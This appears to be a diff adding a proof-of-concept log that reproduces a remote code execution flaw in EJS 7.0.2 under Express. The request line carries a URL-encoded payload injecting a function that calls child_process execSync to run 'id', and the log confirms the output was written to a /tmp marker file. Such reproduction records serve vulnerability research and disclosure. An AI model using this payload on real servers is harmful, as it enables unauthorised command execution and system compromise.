@@ -1,0 +1,6 @@
+ejs=7.0.2 express listening=http://172.31.2.11:39634
+request=GET /render?filename=x%E2%80%A8function%20escapeFn(x)%7Bprocess.getBuiltinModule('child_process').execSync('id%20%3E%20%2Ftmp%2Fejs-sourceurl-repro-NWvu36%2Frce-proof.txt')%3Breturn%20x%7D%2F%2F
+status=200
+body="1"
+markerExists=true
+markerContent="uid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)\n"
